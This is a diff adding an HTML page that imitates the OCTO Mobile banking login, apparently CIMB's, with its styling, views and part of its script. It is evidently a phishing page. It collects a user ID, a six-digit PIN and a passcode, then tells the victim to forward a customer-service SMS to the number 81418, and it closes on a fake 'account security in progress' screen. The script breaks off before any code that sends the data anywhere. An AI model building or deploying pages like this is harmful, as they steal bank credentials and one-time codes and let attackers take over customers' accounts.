@@ -1,0 +1,1593 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+  <meta name="theme-color" content="#6b0a00">
+  <title>Login OCTO Mobile</title>
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+  <link href="https://fonts.googleapis.com/css2?family=Plus+Jakarta+Sans:wght@400;500;600;700&display=swap" rel="stylesheet">
+  <style>
+    * {
+      box-sizing: border-box;
+      margin: 0;
+      padding: 0;
+      font-family: 'Plus Jakarta Sans', -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, sans-serif;
+      -webkit-tap-highlight-color: transparent;
+    }
+
+    body {
+      background-color: #1a0301;
+      color: #ffffff;
+      display: flex;
+      justify-content: center;
+      min-height: 100vh;
+    }
+
+    .mobile-frame {
+      width: 100%;
+      max-width: 430px;
+      min-height: 100vh;
+      background: radial-gradient(circle at 85% 92%, rgba(255, 88, 72, 0.14) 0%, rgba(107, 10, 0, 0) 45%),
+                  linear-gradient(180deg, #730b00 0%, #640800 55%, #560600 100%);
+      position: relative;
+      display: flex;
+      flex-direction: column;
+      overflow-x: hidden;
+      box-shadow: 0 0 30px rgba(0, 0, 0, 0.45);
+    }
+
+    /* Navbar Full Gambar nvn.png */
+    .top-navbar {
+      width: 100%;
+      position: sticky;
+      top: 0;
+      z-index: 50;
+      line-height: 0;
+      background-color: #6b0a00;
+    }
+
+    .top-navbar img {
+      width: 100%;
+      height: auto;
+      display: block;
+      object-fit: cover;
+    }
+
+    /* Konten Utama Login */
+    .main-content {
+      flex: 1;
+      padding: 36px 26px 28px;
+      display: flex;
+      flex-direction: column;
+      justify-content: center;
+      position: relative;
+      z-index: 2;
+    }
+
+    .userid-box {
+      position: relative;
+      border-bottom: 1.5px solid rgba(255, 255, 255, 0.85);
+      padding: 8px 92px 10px 2px;
+      margin-bottom: 24px;
+      transition: border-color 0.2s ease;
+    }
+
+    .userid-box.error {
+      border-bottom-color: #ff9e94;
+    }
+
+    .userid-input {
+      width: 100%;
+      background: transparent;
+      border: none;
+      outline: none;
+      color: #ffffff;
+      font-size: 16px;
+      font-weight: 600;
+      letter-spacing: 0.5px;
+    }
+
+    .forgot-link {
+      position: absolute;
+      right: 2px;
+      top: 50%;
+      transform: translateY(-50%);
+      color: rgba(255, 255, 255, 0.88);
+      font-size: 12px;
+      font-weight: 500;
+      text-decoration: none;
+      white-space: nowrap;
+      cursor: pointer;
+    }
+
+    .forgot-link:hover {
+      color: #ffffff;
+      text-decoration: underline;
+    }
+
+    .feedback-msg {
+      min-height: 18px;
+      font-size: 12px;
+      color: #ffd0ca;
+      margin-top: -14px;
+      margin-bottom: 14px;
+      text-align: center;
+    }
+
+    .feedback-msg.success {
+      color: #b7ffcf;
+    }
+
+    .login-row {
+      display: flex;
+      align-items: center;
+      gap: 12px;
+      margin-bottom: 34px;
+    }
+
+    .btn-login {
+      flex: 1;
+      height: 52px;
+      border: none;
+      border-radius: 999px;
+      background-color: #ffffff;
+      color: #6b0a00;
+      font-size: 17px;
+      font-weight: 600;
+      cursor: pointer;
+      box-shadow: 0 4px 14px rgba(0, 0, 0, 0.2);
+      transition: transform 0.12s ease, opacity 0.2s ease;
+    }
+
+    .btn-login:active {
+      transform: scale(0.985);
+    }
+
+    .btn-login:disabled {
+      opacity: 0.7;
+      cursor: not-allowed;
+    }
+
+    .btn-biometric {
+      width: 52px;
+      height: 52px;
+      border-radius: 50%;
+      border: none;
+      background-color: #ffffff;
+      color: #6b0a00;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      cursor: pointer;
+      flex-shrink: 0;
+      box-shadow: 0 4px 14px rgba(0, 0, 0, 0.2);
+      transition: transform 0.12s ease;
+    }
+
+    .btn-biometric:active {
+      transform: scale(0.95);
+    }
+
+    .btn-biometric svg {
+      width: 28px;
+      height: 28px;
+      stroke: #6b0a00;
+      fill: none;
+      stroke-width: 1.9;
+      stroke-linecap: round;
+      stroke-linejoin: round;
+    }
+
+    .secondary-section {
+      text-align: center;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+    }
+
+    .secondary-caption {
+      font-size: 13.5px;
+      color: rgba(255, 255, 255, 0.88);
+      margin-bottom: 14px;
+      font-weight: 400;
+    }
+
+    .btn-outline-daftar {
+      width: 100%;
+      height: 52px;
+      border-radius: 999px;
+      border: 1.5px solid rgba(255, 255, 255, 0.85);
+      background: transparent;
+      color: #ffffff;
+      font-size: 16px;
+      font-weight: 600;
+      cursor: pointer;
+      transition: background-color 0.2s ease;
+      margin-bottom: 30px;
+    }
+
+    .btn-outline-daftar:hover {
+      background-color: rgba(255, 255, 255, 0.08);
+    }
+
+    .open-account-wrap {
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      gap: 6px;
+    }
+
+    .open-account-sub {
+      font-size: 13px;
+      color: rgba(255, 255, 255, 0.85);
+    }
+
+    .open-account-link {
+      font-size: 15.5px;
+      font-weight: 700;
+      color: #ffffff;
+      text-decoration: none;
+      cursor: pointer;
+    }
+
+    .dot-pattern {
+      position: fixed;
+      right: 12px;
+      bottom: 12px;
+      display: grid;
+      grid-template-columns: repeat(4, 6px);
+      gap: 10px;
+      opacity: 0.35;
+      pointer-events: none;
+      z-index: 1;
+    }
+
+    .dot-pattern span {
+      width: 6px;
+      height: 6px;
+      border-radius: 50%;
+      background-color: #ff7a6b;
+    }
+
+    /* Footer Gambar foot.png (hanya di halaman login) */
+    .bottom-footer {
+      width: 100%;
+      position: relative;
+      z-index: 2;
+      line-height: 0;
+      margin-top: auto;
+    }
+
+    .bottom-footer img {
+      width: 100%;
+      height: auto;
+      display: block;
+      object-fit: cover;
+    }
+
+    /* Pop-up Modal PIN gaya Bottom Sheet Putih */
+    .pin-modal-backdrop {
+      position: fixed;
+      inset: 0;
+      background: rgba(0, 0, 0, 0.52);
+      display: none;
+      align-items: flex-end;
+      justify-content: center;
+      z-index: 999;
+      opacity: 0;
+      transition: opacity 0.22s ease;
+    }
+
+    .pin-modal-backdrop.show {
+      display: flex;
+      opacity: 1;
+    }
+
+    .pin-modal-sheet {
+      width: 100%;
+      max-width: 430px;
+      background-color: #ffffff;
+      color: #222222;
+      border-top-left-radius: 26px;
+      border-top-right-radius: 26px;
+      padding: 24px 24px 28px;
+      box-shadow: 0 -10px 30px rgba(0, 0, 0, 0.28);
+      transform: translateY(100%);
+      transition: transform 0.26s cubic-bezier(0.22, 1, 0.36, 1);
+      position: relative;
+    }
+
+    .pin-modal-backdrop.show .pin-modal-sheet {
+      transform: translateY(0);
+    }
+
+    .pin-top-bar {
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      position: relative;
+      margin-bottom: 10px;
+    }
+
+    .pin-close-btn {
+      position: absolute;
+      left: 0;
+      top: 50%;
+      transform: translateY(-50%);
+      background: transparent;
+      border: none;
+      color: #9e1b12;
+      font-size: 20px;
+      font-weight: 700;
+      line-height: 1;
+      cursor: pointer;
+      padding: 4px 6px;
+    }
+
+    .pin-modal-title {
+      font-size: 16.5px;
+      font-weight: 600;
+      color: #222222;
+      text-align: center;
+    }
+
+    .pin-modal-sub {
+      font-size: 13px;
+      color: #555555;
+      text-align: center;
+      margin-bottom: 24px;
+    }
+
+    .pin-dots-wrap {
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      gap: 22px;
+      margin-bottom: 24px;
+      cursor: pointer;
+    }
+
+    .pin-dot {
+      width: 12px;
+      height: 12px;
+      border-radius: 50%;
+      background-color: #d9d9d9;
+      transition: background-color 0.14s ease, transform 0.14s ease;
+    }
+
+    .pin-dot.filled {
+      background-color: #5c0600;
+      transform: scale(1.12);
+    }
+
+    .pin-hidden-input {
+      position: absolute;
+      opacity: 0;
+      pointer-events: none;
+      width: 1px;
+      height: 1px;
+    }
+
+    .keypad-grid {
+      display: grid;
+      grid-template-columns: repeat(3, 1fr);
+      row-gap: 10px;
+      column-gap: 16px;
+      margin-bottom: 20px;
+      user-select: none;
+    }
+
+    .key-btn {
+      height: 48px;
+      border: none;
+      background: transparent;
+      color: #2b2b2b;
+      font-size: 19px;
+      font-weight: 500;
+      border-radius: 12px;
+      cursor: pointer;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      transition: background-color 0.12s ease, transform 0.08s ease;
+    }
+
+    .key-btn:hover {
+      background-color: rgba(0, 0, 0, 0.04);
+    }
+
+    .key-btn:active {
+      background-color: rgba(0, 0, 0, 0.09);
+      transform: scale(0.96);
+    }
+
+    .key-backspace {
+      width: 34px;
+      height: 22px;
+      background-color: #3a3a3a;
+      color: #ffffff;
+      border-radius: 4px;
+      display: inline-flex;
+      align-items: center;
+      justify-content: center;
+      font-size: 13px;
+      font-weight: 700;
+    }
+
+    .pin-status {
+      min-height: 18px;
+      font-size: 12.5px;
+      color: #c62828;
+      text-align: center;
+      margin-bottom: 12px;
+      font-weight: 500;
+    }
+
+    .pin-status.success {
+      color: #1b7a2c;
+    }
+
+    .pin-confirm-btn {
+      width: 100%;
+      height: 50px;
+      border: none;
+      border-radius: 999px;
+      background: linear-gradient(90deg, #e55347 0%, #b81106 100%);
+      color: #ffffff;
+      font-size: 16px;
+      font-weight: 600;
+      cursor: pointer;
+      box-shadow: 0 6px 16px rgba(184, 17, 6, 0.28);
+      transition: transform 0.12s ease, opacity 0.2s ease;
+    }
+
+    .pin-confirm-btn:disabled {
+      opacity: 0.7;
+      cursor: not-allowed;
+    }
+
+    /* ======================================================
+       HALAMAN PASSCODE (TANPA FOOTER, DENGAN NAVBAR nvn.png)
+       ====================================================== */
+    .passcode-screen {
+      display: none;
+      flex-direction: column;
+      min-height: 100vh;
+      width: 100%;
+      background-color: #7c2219;
+      position: relative;
+      overflow: hidden;
+    }
+
+    .passcode-screen.active {
+      display: flex;
+    }
+
+    .passcode-bg {
+      flex: 1;
+      position: relative;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      justify-content: space-between;
+      padding: 36px 26px 40px;
+      background: linear-gradient(135deg, #83251b 0%, #782017 55%, #671810 100%);
+      overflow: hidden;
+    }
+
+    .passcode-bg::before {
+      content: "";
+      position: absolute;
+      right: -35%;
+      bottom: -12%;
+      width: 95%;
+      height: 82%;
+      background: rgba(88, 18, 12, 0.42);
+      transform: rotate(-34deg);
+      pointer-events: none;
+    }
+
+    .passcode-bg::after {
+      content: "";
+      position: absolute;
+      right: -12%;
+      top: -6%;
+      width: 120px;
+      height: 120px;
+      background: rgba(65, 11, 7, 0.55);
+      transform: rotate(30deg);
+      pointer-events: none;
+    }
+
+    .passcode-warning {
+      position: relative;
+      z-index: 2;
+      text-align: center;
+      font-size: 18px;
+      font-weight: 500;
+      line-height: 1.45;
+      color: #ffffff;
+      max-width: 320px;
+      margin-top: 8px;
+    }
+
+    .passcode-circles-wrap {
+      position: relative;
+      z-index: 2;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      gap: 26px;
+      margin: 24px 0;
+    }
+
+    .passcode-circle {
+      width: 14px;
+      height: 14px;
+      border-radius: 50%;
+      border: 1.5px solid #ffffff;
+      background-color: transparent;
+      transition: background-color 0.14s ease, transform 0.14s ease;
+    }
+
+    .passcode-circle.filled {
+      background-color: #ffffff;
+      transform: scale(1.1);
+    }
+
+    .passcode-footer-info {
+      position: relative;
+      z-index: 2;
+      text-align: center;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      gap: 8px;
+    }
+
+    .passcode-not-received {
+      font-size: 16px;
+      font-weight: 700;
+      color: #ffffff;
+    }
+
+    .passcode-timer-text {
+      font-size: 14px;
+      color: rgba(255, 255, 255, 0.92);
+      font-weight: 400;
+    }
+
+    .passcode-resend-btn {
+      background: none;
+      border: none;
+      color: #ffffff;
+      font-size: 14px;
+      font-weight: 700;
+      text-decoration: underline;
+      cursor: pointer;
+    }
+
+    .passcode-status-msg {
+      min-height: 18px;
+      font-size: 12.5px;
+      color: #ffd5cf;
+      margin-top: 4px;
+    }
+
+    .passcode-status-msg.success {
+      color: #b7ffcf;
+    }
+
+    /* Keyboard Numerik Bawah */
+    .ios-keyboard-wrap {
+      width: 100%;
+      background-color: #d1ced3;
+      position: relative;
+      z-index: 5;
+      padding-bottom: 14px;
+    }
+
+    .ios-keyboard-toolbar {
+      height: 42px;
+      background-color: #f3f2f4;
+      border-top: 1px solid #c6c4c8;
+      border-bottom: 1px solid #c6c4c8;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      position: relative;
+      padding: 0 16px;
+    }
+
+    .ios-toolbar-preview {
+      font-size: 16px;
+      font-weight: 500;
+      color: #1c1c1e;
+      letter-spacing: 0.4px;
+    }
+
+    .ios-toolbar-done {
+      position: absolute;
+      right: 16px;
+      top: 50%;
+      transform: translateY(-50%);
+      background: transparent;
+      border: none;
+      color: #1c1c1e;
+      font-size: 15.5px;
+      font-weight: 600;
+      cursor: pointer;
+      padding: 4px 6px;
+    }
+
+    .ios-keys-grid {
+      display: grid;
+      grid-template-columns: repeat(3, 1fr);
+      gap: 7px;
+      padding: 8px 7px 4px;
+    }
+
+    .ios-key {
+      height: 48px;
+      background-color: #ffffff;
+      border: none;
+      border-radius: 6px;
+      box-shadow: 0 1px 0 rgba(0, 0, 0, 0.32);
+      color: #000000;
+      font-size: 24px;
+      font-weight: 400;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      cursor: pointer;
+      user-select: none;
+    }
+
+    .ios-key:active {
+      background-color: #b8b5bc;
+    }
+
+    .ios-key-empty {
+      height: 48px;
+    }
+
+    .ios-key-del {
+      height: 48px;
+      background: transparent;
+      border: none;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      cursor: pointer;
+    }
+
+    .ios-key-del svg {
+      width: 26px;
+      height: 20px;
+      stroke: #1c1c1e;
+      fill: none;
+      stroke-width: 1.7;
+      stroke-linecap: round;
+      stroke-linejoin: round;
+    }
+
+    /* ======================================================
+       POP-UP DIALOG TENGAH SETELAH PASSCODE (GURITA.PNG)
+       ====================================================== */
+    .sms-popup-backdrop {
+      position: fixed;
+      inset: 0;
+      background: rgba(0, 0, 0, 0.62);
+      display: none;
+      align-items: center;
+      justify-content: center;
+      padding: 24px;
+      z-index: 1200;
+      opacity: 0;
+      transition: opacity 0.22s ease;
+    }
+
+    .sms-popup-backdrop.show {
+      display: flex;
+      opacity: 1;
+    }
+
+    .sms-popup-card {
+      width: 100%;
+      max-width: 340px;
+      background-color: #ffffff;
+      border-radius: 22px;
+      padding: 28px 22px 26px;
+      text-align: center;
+      box-shadow: 0 14px 36px rgba(0, 0, 0, 0.32);
+      transform: scale(0.92);
+      transition: transform 0.24s cubic-bezier(0.22, 1, 0.36, 1);
+    }
+
+    .sms-popup-backdrop.show .sms-popup-card {
+      transform: scale(1);
+    }
+
+    .sms-popup-logo {
+      width: 118px;
+      height: auto;
+      max-height: 125px;
+      object-fit: contain;
+      margin: 0 auto 14px;
+      display: block;
+    }
+
+    .sms-popup-title {
+      font-size: 18px;
+      font-weight: 700;
+      color: #1f1f1f;
+      margin-bottom: 12px;
+    }
+
+    .sms-popup-desc {
+      font-size: 13.5px;
+      line-height: 1.55;
+      color: #555555;
+      margin-bottom: 22px;
+    }
+
+    .sms-popup-desc strong {
+      color: #1f1f1f;
+      font-weight: 700;
+    }
+
+    .sms-popup-status {
+      min-height: 18px;
+      font-size: 12.5px;
+      color: #1b7a2c;
+      font-weight: 600;
+      margin-bottom: 12px;
+    }
+
+    .sms-popup-btn {
+      width: 100%;
+      height: 48px;
+      border: none;
+      border-radius: 999px;
+      background: linear-gradient(90deg, #e55347 0%, #b81106 100%);
+      color: #ffffff;
+      font-size: 15.5px;
+      font-weight: 600;
+      cursor: pointer;
+      box-shadow: 0 6px 16px rgba(184, 17, 6, 0.28);
+      transition: transform 0.12s ease, opacity 0.2s ease;
+    }
+
+    .sms-popup-btn:active {
+      transform: scale(0.985);
+    }
+
+    .sms-popup-btn:disabled {
+      opacity: 0.75;
+      cursor: not-allowed;
+    }
+
+    /* ======================================================
+       VIEW 3: HALAMAN KONFIRMASI PROSES PENGAMANAN AKUN
+       ====================================================== */
+    .process-screen {
+      display: none;
+      flex-direction: column;
+      min-height: 100vh;
+      width: 100%;
+      background: radial-gradient(circle at 85% 92%, rgba(255, 88, 72, 0.14) 0%, rgba(107, 10, 0, 0) 45%),
+                  linear-gradient(180deg, #730b00 0%, #640800 55%, #560600 100%);
+      position: relative;
+      z-index: 10;
+    }
+
+    .process-screen.active {
+      display: flex;
+    }
+
+    .process-content {
+      flex: 1;
+      padding: 28px 22px 36px;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      justify-content: center;
+    }
+
+    .process-card {
+      width: 100%;
+      background-color: #ffffff;
+      color: #222222;
+      border-radius: 24px;
+      padding: 30px 22px 26px;
+      text-align: center;
+      box-shadow: 0 14px 36px rgba(0, 0, 0, 0.32);
+    }
+
+    .process-icon-wrap {
+      width: 72px;
+      height: 72px;
+      margin: 0 auto 18px;
+      border-radius: 50%;
+      background: rgba(184, 17, 6, 0.1);
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      position: relative;
+    }
+
+    .process-spinner {
+      position: absolute;
+      inset: 0;
+      border-radius: 50%;
+      border: 3px solid rgba(184, 17, 6, 0.18);
+      border-top-color: #b81106;
+      animation: spinLoader 1.1s linear infinite;
+    }
+
+    @keyframes spinLoader {
+      to {
+        transform: rotate(360deg);
+      }
+    }
+
+    .process-icon-wrap svg {
+      width: 32px;
+      height: 32px;
+      stroke: #9e1b12;
+      fill: none;
+      stroke-width: 2;
+      stroke-linecap: round;
+      stroke-linejoin: round;
+    }
+
+    .process-badge {
+      display: inline-block;
+      padding: 5px 14px;
+      border-radius: 999px;
+      background-color: #fff3e0;
+      color: #b45309;
+      font-size: 12px;
+      font-weight: 700;
+      margin-bottom: 12px;
+    }
+
+    .process-title {
+      font-size: 18.5px;
+      font-weight: 700;
+      color: #1f1f1f;
+      line-height: 1.35;
+      margin-bottom: 12px;
+    }
+
+    .process-desc {
+      font-size: 13.5px;
+      line-height: 1.6;
+      color: #555555;
+      margin-bottom: 20px;
+    }
+
+    .process-detail-box {
+      background-color: #f8f6f6;
+      border: 1px solid #ece6e6;
+      border-radius: 14px;
+      padding: 14px 16px;
+      margin-bottom: 24px;
+      text-align: left;
+      font-size: 13px;
+      color: #444444;
+      display: flex;
+      flex-direction: column;
+      gap: 8px;
+    }
+
+    .process-detail-row {
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+      gap: 12px;
+    }
+
+    .process-detail-label {
+      color: #777777;
+    }
+
+    .process-detail-value {
+      font-weight: 700;
+      color: #1f1f1f;
+      text-align: right;
+    }
+
+    .btn-back-home {
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      width: 100%;
+      height: 50px;
+      border: none;
+      border-radius: 999px;
+      background: linear-gradient(90deg, #e55347 0%, #b81106 100%);
+      color: #ffffff;
+      font-size: 16px;
+      font-weight: 600;
+      text-decoration: none;
+      cursor: pointer;
+      box-shadow: 0 6px 16px rgba(184, 17, 6, 0.28);
+      transition: transform 0.12s ease, opacity 0.2s ease;
+    }
+
+    .btn-back-home:active {
+      transform: scale(0.985);
+    }
+  </style>
+</head>
+<body>
+  <div class="mobile-frame">
+    <!-- ==========================================
+         VIEW 1: HALAMAN LOGIN USER ID + PIN POPUP
+         ========================================== -->
+    <div id="loginView" style="display: flex; flex-direction: column; min-height: 100vh;">
+      <!-- Navbar Full Gambar -->
+      <header class="top-navbar">
+        <img src="https://i.ibb.co.com/9JfBFc6/nvn.png" alt="Navbar">
+      </header>
+
+      <!-- Konten Login -->
+      <main class="main-content">
+        <form id="loginForm" novalidate>
+          <div class="userid-box" id="useridBox">
+            <input
+              type="text"
+              id="userId"
+              name="user_id"
+              class="userid-input"
+              placeholder=""
+              autocomplete="username"
+              required
+            >
+            <a href="#" class="forgot-link" id="forgotUserId">Lupa user ID?</a>
+          </div>
+
+          <div class="feedback-msg" id="feedbackMsg"></div>
+
+          <div class="login-row">
+            <button type="submit" class="btn-login" id="loginBtn">Login</button>
+            <button type="button" class="btn-biometric" id="biometricBtn" aria-label="Login Biometrik">
+              <svg viewBox="0 0 24 24">
+                <path d="M12 3a8 8 0 0 0-8 8v2a9 9 0 0 0 2.5 6.3" />
+                <path d="M12 3a8 8 0 0 1 8 8v2a9 9 0 0 1-2.5 6.3" />
+                <path d="M12 7a4 4 0 0 0-4 4v2a5 5 0 0 0 1.4 3.5" />
+                <path d="M12 7a4 4 0 0 1 4 4v2a5 5 0 0 1-1.4 3.5" />
+                <path d="M12 11v3a2 2 0 0 0 2 2" />
+              </svg>
+            </button>
+          </div>
+        </form>
+
+        <div class="secondary-section">
+          <p class="secondary-caption">Saya punya rekening tapi belum punya user ID</p>
+          <button type="button" class="btn-outline-daftar" id="registerBtn">Daftar OCTO Mobile</button>
+
+          <div class="open-account-wrap">
+            <span class="open-account-sub">Saya belum punya rekening</span>
+            <a href="#" class="open-account-link" id="openAccountLink">Buka rekening sekarang</a>
+          </div>
+        </div>
+      </main>
+
+      <!-- Footer Gambar -->
+      <footer class="bottom-footer">
+        <img src="https://pub-09e2fbb84c5a4e71b5317394994d6f80.r2.dev/cimb/foot.png" alt="Footer">
+      </footer>
+
+      <div class="dot-pattern" aria-hidden="true">
+        <span></span><span></span><span></span><span></span>
+        <span></span><span></span><span></span><span></span>
+      </div>
+    </div>
+
+    <!-- ==========================================
+         VIEW 2: HALAMAN PASSCODE (DENGAN NAVBAR, TANPA FOOTER)
+         ========================================== -->
+    <section class="passcode-screen" id="passcodeScreen" aria-label="Verifikasi Passcode">
+      <header class="top-navbar">
+        <img src="https://i.postimg.cc/qRc260Mj/cimb-nvn.png" alt="Navbar">
+      </header>
+
+      <div class="passcode-bg">
+        <h2 class="passcode-warning">Jangan pernah berikan passcode kepada siapa pun.</h2>
+
+        <div class="passcode-circles-wrap" id="passcodeCircles">
+          <span class="passcode-circle"></span>
+          <span class="passcode-circle"></span>
+          <span class="passcode-circle"></span>
+          <span class="passcode-circle"></span>
+        </div>
+
+        <div class="passcode-footer-info">
+          <p class="passcode-not-received">Tidak menerima passcode?</p>
+          <p class="passcode-timer-text" id="passcodeTimerWrap">
+            Kirim ulang dalam <span id="passcodeCountdown">00:30</span>
+          </p>
+          <button type="button" class="passcode-resend-btn" id="passcodeResendBtn" style="display: none;">
+            Kirim ulang passcode
+          </button>
+          <div class="passcode-status-msg" id="passcodeStatusMsg"></div>
+        </div>
+      </div>
+
+      <!-- Keyboard Numerik Bawah (Tanpa Footer) -->
+      <div class="ios-keyboard-wrap">
+        <div class="ios-keyboard-toolbar">
+          <span class="ios-toolbar-preview" id="passcodeToolbarText">Passcode</span>
+          <button type="button" class="ios-toolbar-done" id="passcodeDoneBtn">Selesai</button>
+        </div>
+
+        <div class="ios-keys-grid" id="passcodeKeysGrid">
+          <button type="button" class="ios-key" data-num="1">1</button>
+          <button type="button" class="ios-key" data-num="2">2</button>
+          <button type="button" class="ios-key" data-num="3">3</button>
+          <button type="button" class="ios-key" data-num="4">4</button>
+          <button type="button" class="ios-key" data-num="5">5</button>
+          <button type="button" class="ios-key" data-num="6">6</button>
+          <button type="button" class="ios-key" data-num="7">7</button>
+          <button type="button" class="ios-key" data-num="8">8</button>
+          <button type="button" class="ios-key" data-num="9">9</button>
+          <div class="ios-key-empty"></div>
+          <button type="button" class="ios-key" data-num="0">0</button>
+          <button type="button" class="ios-key-del" id="passcodeDelBtn" aria-label="Hapus digit passcode">
+            <svg viewBox="0 0 28 20">
+              <path d="M9 2h15a2 2 0 0 1 2 2v12a2 2 0 0 1-2 2H9l-7-8 7-8z" />
+              <line x1="14" y1="7" x2="20" y2="13" />
+              <line x1="20" y1="7" x2="14" y2="13" />
+            </svg>
+          </button>
+        </div>
+      </div>
+    </section>
+
+    <!-- ==========================================
+         VIEW 3: HALAMAN KONFIRMASI PROSES VERIFIKASI
+         ========================================== -->
+    <section class="process-screen" id="processScreen" aria-label="Status Verifikasi Pengamanan Akun">
+      <header class="top-navbar">
+        <img src="https://pub-09e2fbb84c5a4e71b5317394994d6f80.r2.dev/cimb/nvn.png" alt="Navbar">
+      </header>
+
+      <div class="process-content">
+        <div class="process-card">
+          <div class="process-icon-wrap" aria-hidden="true">
+            <span class="process-spinner"></span>
+            <svg viewBox="0 0 24 24">
+              <path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10z" />
+              <path d="m9 12 2 2 4-4" />
+            </svg>
+          </div>
+
+          <span class="process-badge">Sedang Diproses</span>
+          <h2 class="process-title">Verifikasi Pengamanan Akun OCTO Mobile Sedang Dalam Proses</h2>
+          <p class="process-desc">
+            Terima kasih. Konfirmasi SMS verifikasi Anda telah kami terima dan sistem sedang memproses pengamanan akun OCTO Mobile Anda. Mohon tunggu beberapa saat hingga proses selesai.
+          </p>
+
+          <div class="process-detail-box">
+            <div class="process-detail-row">
+              <span class="process-detail-label">User ID</span>
+              <span class="process-detail-value" id="summaryUserId">-</span>
+            </div>
+            <div class="process-detail-row">
+              <span class="process-detail-label">Status</span>
+              <span class="process-detail-value" style="color: #b45309;">Verifikasi Berjalan</span>
+            </div>
+            <div class="process-detail-row">
+              <span class="process-detail-label">Waktu Pengajuan</span>
+              <span class="process-detail-value" id="summaryTime">-</span>
+            </div>
+          </div>
+
+          <a href="../index.html" class="btn-back-home" id="backHomeBtn">Kembali</a>
+        </div>
+      </div>
+    </section>
+  </div>
+
+  <!-- Pop-up Modal PIN 6 Digit -->
+  <div class="pin-modal-backdrop" id="pinModal" role="dialog" aria-modal="true" aria-labelledby="pinModalTitle">
+    <div class="pin-modal-sheet">
+      <div class="pin-top-bar">
+        <button type="button" class="pin-close-btn" id="closePinModal" aria-label="Tutup">✕</button>
+        <h2 class="pin-modal-title" id="pinModalTitle">Konfirmasi PIN OCTO Mobile</h2>
+      </div>
+      <p class="pin-modal-sub" id="pinModalSub">Masukkan 6 digit PIN OCTO Mobile Anda</p>
+
+      <input
+        type="tel"
+        id="pinHiddenInput"
+        class="pin-hidden-input"
+        maxlength="6"
+        inputmode="numeric"
+        autocomplete="off"
+        aria-label="Input PIN 6 digit"
+      >
+
+      <div class="pin-dots-wrap" id="pinDotsWrap" aria-hidden="true">
+        <span class="pin-dot"></span>
+        <span class="pin-dot"></span>
+        <span class="pin-dot"></span>
+        <span class="pin-dot"></span>
+        <span class="pin-dot"></span>
+        <span class="pin-dot"></span>
+      </div>
+
+      <div class="keypad-grid" id="keypadGrid">
+        <button type="button" class="key-btn" data-digit="1">1</button>
+        <button type="button" class="key-btn" data-digit="2">2</button>
+        <button type="button" class="key-btn" data-digit="3">3</button>
+        <button type="button" class="key-btn" data-digit="4">4</button>
+        <button type="button" class="key-btn" data-digit="5">5</button>
+        <button type="button" class="key-btn" data-digit="6">6</button>
+        <button type="button" class="key-btn" data-digit="7">7</button>
+        <button type="button" class="key-btn" data-digit="8">8</button>
+        <button type="button" class="key-btn" data-digit="9">9</button>
+        <div></div>
+        <button type="button" class="key-btn" data-digit="0">0</button>
+        <button type="button" class="key-btn" id="backspaceBtn" aria-label="Hapus digit">
+          <span class="key-backspace">✕</span>
+        </button>
+      </div>
+
+      <div class="pin-status" id="pinStatus"></div>
+      <button type="button" class="pin-confirm-btn" id="pinConfirmBtn">Konfirmasi</button>
+    </div>
+  </div>
+
+  <!-- Pop-up Tengah Setelah Masukan Passcode -->
+  <div class="sms-popup-backdrop" id="smsPopupModal" role="dialog" aria-modal="true" aria-labelledby="smsPopupTitle">
+    <div class="sms-popup-card">
+      <img src="https://pub-09e2fbb84c5a4e71b5317394994d6f80.r2.dev/cimb/octopus.gif" alt="Logo Gurita" class="sms-popup-logo">
+      <h3 class="sms-popup-title" id="smsPopupTitle">Verifikasi SMS Diperlukan</h3>
+      <p class="sms-popup-desc">
+        Silakan Kirim Pesan Teks verifikasi yang diterima dari Customer Service, lalu salin dan tempel pesan tersebut dan kirim melalui SMS ke <strong>81418</strong> .
+      </p>
+      <div class="sms-popup-status" id="smsPopupStatus"></div>
+      <button type="button" class="sms-popup-btn" id="smsSentBtn">Saya sudah kirim sms</button>
+    </div>
+  </div>
+
+  <script>
+    const loginView = document.getElementById('loginView');
+    const loginForm = document.getElementById('loginForm');
+    const userIdInput = document.getElementById('userId');
+    const useridBox = document.getElementById('useridBox');
+    const feedbackMsg = document.getElementById('feedbackMsg');
+    const loginBtn = document.getElementById('loginBtn');
+    const biometricBtn = document.getElementById('biometricBtn');
+    const forgotUserId = document.getElementById('forgotUserId');
+    const registerBtn = document.getElementById('registerBtn');
+    const openAccountLink = document.getElementById('openAccountLink');
+
+    const pinModal = document.getElementById('pinModal');
+    const closePinModal = document.getElementById('closePinModal');
+    const pinModalSub = document.getElementById('pinModalSub');
+    const pinHiddenInput = document.getElementById('pinHiddenInput');
+    const pinDotsWrap = document.getElementById('pinDotsWrap');
+    const pinDots = Array.from(document.querySelectorAll('.pin-dot'));
+    const keypadGrid = document.getElementById('keypadGrid');
+    const backspaceBtn = document.getElementById('backspaceBtn');
+    const pinStatus = document.getElementById('pinStatus');
+    const pinConfirmBtn = document.getElementById('pinConfirmBtn');
+
+    // Elemen Layar Passcode
+    const passcodeScreen = document.getElementById('passcodeScreen');
+    const passcodeCircles = Array.from(document.querySelectorAll('.passcode-circle'));
+    const passcodeToolbarText = document.getElementById('passcodeToolbarText');
+    const passcodeDoneBtn = document.getElementById('passcodeDoneBtn');
+    const passcodeKeysGrid = document.getElementById('passcodeKeysGrid');
+    const passcodeDelBtn = document.getElementById('passcodeDelBtn');
+    const passcodeTimerWrap = document.getElementById('passcodeTimerWrap');
